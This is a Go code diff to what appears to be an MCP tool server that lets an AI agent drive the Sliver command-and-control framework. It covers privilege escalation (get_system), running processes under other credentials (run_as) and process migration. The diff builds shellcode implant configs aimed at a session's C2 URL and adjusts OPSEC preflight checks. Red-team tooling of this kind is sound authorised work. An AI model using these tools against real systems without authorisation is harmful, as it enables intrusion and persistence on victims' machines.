@@ -130,12 +130,12 @@ func withOPSECWarning(warning, text string) string {
 }
 
 func (s *Service) opsecPreflight(ctx context.Context, sessionID, tool string) (string, *mcp.CallToolResult) {
+	if err := validateRequired(sessionID, "session_id"); err != nil {
+		return "", errorResult(err)
+	}
 	mode := opsec.Mode()
 	if mode == "silent" || !opsec.HighRisk(tool) {
 		return "", nil
-	}
-	if err := validateRequired(sessionID, "session_id"); err != nil {
-		return "", errorResult(err)
 	}
 	var processes *sliverpb.Ps
 	err := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
@@ -310,15 +310,58 @@ func (s *Service) sideload(ctx context.Context, _ *mcp.CallToolRequest, input si
 	return textResult(withOPSECWarning(warning, output), false), nil, nil
 }
 
+func (s *Service) implantConfigForSession(ctx context.Context, sessionID string) (*clientpb.Session, *clientpb.ImplantConfig, error) {
+	var inventory *clientpb.Sessions
+	err := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
+		var err error
+		inventory, err = rpc.GetSessions(ctx, &commonpb.Empty{})
+		return err
+	})
+	if err != nil {
+		return nil, nil, err
+	}
+	var session *clientpb.Session
+	if inventory != nil {
+		for _, candidate := range inventory.Sessions {
+			if candidate.ID == sessionID {
+				session = candidate
+				break
+			}
+		}
+	}
+	if session == nil {
+		return nil, nil, fmt.Errorf("Session not found")
+	}
+	if session.ActiveC2 == "" {
+		return nil, nil, fmt.Errorf("No ActiveC2 URL on session. Cannot build an implant config without a valid C2 endpoint.")
+	}
+	goos, goarch := session.OS, session.Arch
+	if goos == "" {
+		goos = "windows"
+	}
+	if goarch == "" {
+		goarch = "amd64"
+	}
+	config := &clientpb.ImplantConfig{
+		GOOS: goos, GOARCH: goarch, C2: []*clientpb.ImplantC2{{URL: session.ActiveC2}},
+		Format: clientpb.OutputFormat_SHELLCODE, IsShellcode: true, HTTPC2ConfigName: "default",
+	}
+	return session, config, nil
+}
+
 func (s *Service) getSystem(ctx context.Context, _ *mcp.CallToolRequest, input getSystemInput) (*mcp.CallToolResult, any, error) {
 	warning, blocked := s.opsecPreflight(ctx, input.SessionID, "sliver_get_system")
 	if blocked != nil {
 		return blocked, nil, nil
 	}
+	_, config, err := s.implantConfigForSession(ctx, input.SessionID)
+	if err != nil {
+		return errorResult(err), nil, nil
+	}
 	var result *sliverpb.GetSystem
 	rpcErr := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
 		var err error
-		result, err = rpc.GetSystem(ctx, &clientpb.GetSystemReq{HostingProcess: input.Process, Request: sessionRequest(input.SessionID)})
+		result, err = rpc.GetSystem(ctx, &clientpb.GetSystemReq{HostingProcess: input.Process, Config: config, Request: sessionRequest(input.SessionID)})
 		return err
 	})
 	if rpcErr != nil {
@@ -372,17 +415,13 @@ func (s *Service) runAs(ctx context.Context, _ *mcp.CallToolRequest, input runAs
 	if err := validateRequired(input.Exe, "exe"); err != nil {
 		return errorResult(err), nil, nil
 	}
-	args, err := splitArguments(input.Args)
-	if err != nil {
-		return errorResult(err), nil, nil
-	}
 	if input.Domain == "" {
 		input.Domain = "."
 	}
 	var result *sliverpb.RunAs
 	rpcErr := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
 		var err error
-		result, err = rpc.RunAs(ctx, &sliverpb.RunAsReq{Username: input.Username, ProcessName: input.Exe, Args: strings.Join(args, " "), Domain: input.Domain, Password: input.Password, Request: sessionRequest(input.SessionID)})
+		result, err = rpc.RunAs(ctx, &sliverpb.RunAsReq{Username: input.Username, ProcessName: input.Exe, Args: input.Args, Domain: input.Domain, Password: input.Password, Request: sessionRequest(input.SessionID)})
 		return err
 	})
 	if rpcErr != nil {
@@ -448,42 +487,20 @@ func (s *Service) revertToSelf(ctx context.Context, _ *mcp.CallToolRequest, inpu
 }
 
 func (s *Service) migrate(ctx context.Context, _ *mcp.CallToolRequest, input migrateInput) (*mcp.CallToolResult, any, error) {
+	if err := validateRequired(input.SessionID, "session_id"); err != nil {
+		return errorResult(err), nil, nil
+	}
+	if input.PID == 0 {
+		return errorResult(fmt.Errorf("pid must be greater than zero")), nil, nil
+	}
 	warning, blocked := s.opsecPreflight(ctx, input.SessionID, "sliver_migrate")
 	if blocked != nil {
 		return blocked, nil, nil
 	}
-	var inventory *clientpb.Sessions
-	err := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
-		var err error
-		inventory, err = rpc.GetSessions(ctx, &commonpb.Empty{})
-		return err
-	})
+	session, config, err := s.implantConfigForSession(ctx, input.SessionID)
 	if err != nil {
 		return errorResult(err), nil, nil
 	}
-	var session *clientpb.Session
-	if inventory != nil {
-		for _, candidate := range inventory.Sessions {
-			if candidate.ID == input.SessionID {
-				session = candidate
-				break
-			}
-		}
-	}
-	if session == nil {
-		return errorResult(fmt.Errorf("Session not found")), nil, nil
-	}
-	if session.ActiveC2 == "" {
-		return errorResult(fmt.Errorf("No ActiveC2 URL on session. Cannot migrate without a valid C2 endpoint.")), nil, nil
-	}
-	goos, goarch := session.OS, session.Arch
-	if goos == "" {
-		goos = "windows"
-	}
-	if goarch == "" {
-		goarch = "amd64"
-	}
-	config := &clientpb.ImplantConfig{GOOS: goos, GOARCH: goarch, C2: []*clientpb.ImplantC2{{URL: session.ActiveC2}}, Format: clientpb.OutputFormat_SHELLCODE, IsShellcode: true, HTTPC2ConfigName: "default"}
 	var result *sliverpb.Migrate
 	rpcErr := s.backend.Do(ctx, func(ctx context.Context, rpc rpcpb.SliverRPCClient) error {
 		var err error
@@ -498,6 +515,9 @@ func (s *Service) migrate(ctx context.Context, _ *mcp.CallToolRequest, input mig
 	}
 	if err := embeddedResponseError(result.Response, nil); err != nil {
 		return errorResult(err), nil, nil
+	}
+	if !result.Success {
+		return errorResult(fmt.Errorf("migration to PID %d was unsuccessful", input.PID)), nil, nil
 	}
 	return jsonResult(struct {
 		OPSECWarning string `json:"opsec_warning,omitempty"`
